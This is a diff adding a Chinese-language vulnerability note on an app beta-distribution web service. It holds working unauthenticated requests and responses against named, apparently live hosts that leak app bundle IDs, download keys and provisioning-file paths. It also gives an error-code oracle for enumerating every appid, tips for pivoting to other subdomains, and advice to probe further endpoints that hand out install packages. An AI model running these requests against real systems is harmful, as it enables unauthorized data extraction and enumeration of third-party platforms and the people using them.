@@ -1,0 +1,41 @@
+# 「App 内测分发」SPA —— /clientapi/app/* 未授权应用元数据读取
+
+## 指纹
+- 首页是 SPA 外壳，路径 /<appid>（短随机小写字母数字）当应用标识，/<appid>/ 走 SPA fallback。
+- 前端 bundle 经 javascript-obfuscator 混淆（字符串数组 base64+RC4），接口名可从解码后的碎片里捞：
+  /clientapi/app/getinfo、checkcode、checkdcod、apkurl、md、webclip；/mapi/plist 可用。
+- 客户端接口前缀 /clientapi/，返回 JSON，成功为 code=0 + "success"。
+
+## 请求（无 Cookie / 无 Token / 无 Referer）
+
+GET /clientapi/app/getinfo?appid=1vl2ne HTTP/1.1
+Host: mju4mzrkztblz.yjxyu.com
+User-Agent: curl
+
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+
+{"code":0,"message":"success","data":{"appid":"1vl2ne","bid":"com.t666form.a6test","pwd":"","installMode":"public","downloadMode":"inhouse","downloadKey":"1793794958_30bf...","jumpFileUrl":"/publicres/res/jump.mobileprovision",...}}
+
+GET /clientapi/app/webclip?appid=1vl2ne HTTP/1.1
+Host: mju4mzrkztblz.yjxyu.com
+
+HTTP/1.1 200 OK
+
+{"code":0,"message":"success","data":{"name":"...","lastUpdateTime":"2026-11-04 16:04:37","jump":"/publicres/res/jump.mobileprovision","page":"https://ywy1ndux.yjxyu.com/1vl2ne"}}
+
+## 存在性 oracle
+GET /clientapi/app/getinfo?appid=ADMIN → {"code":501,"message":"应用【ADMIN】不存在"}
+- appid 大小写不敏感（ADMIN == admin）。
+- POST 同路径 → 404，说明只有 GET 路由，别用 POST 探测。
+
+## 泄露面与用途
+- bid = 目标 App 包名（com.*），可作后续同族资产/后台入口的搜索种子。
+- installMode=public / downloadMode=inhouse 说明安装链形态；downloadKey 是分发下载的私有键。
+- jumpFileUrl / jump 指向 /publicres/res/*.mobileprovision（iOS OTA 描述文件）。
+- webclip.page 直接给出另一个子域上的真实页面地址 —— 泛解析 CDN 下每个应用可能挂在别的子域，可用于扩散。
+- 507/501 二分可低成本枚举平台上全部 appid。
+
+## 注意
+- 与后台管理面无关，属客户端只读接口；本漏洞只泄露元数据，不含账号口令。
+- 其余客户端接口（checkcode / checkdcod 校验提取码、apkurl / md / plist 取安装包）同样在无鉴权面上，可一并试。
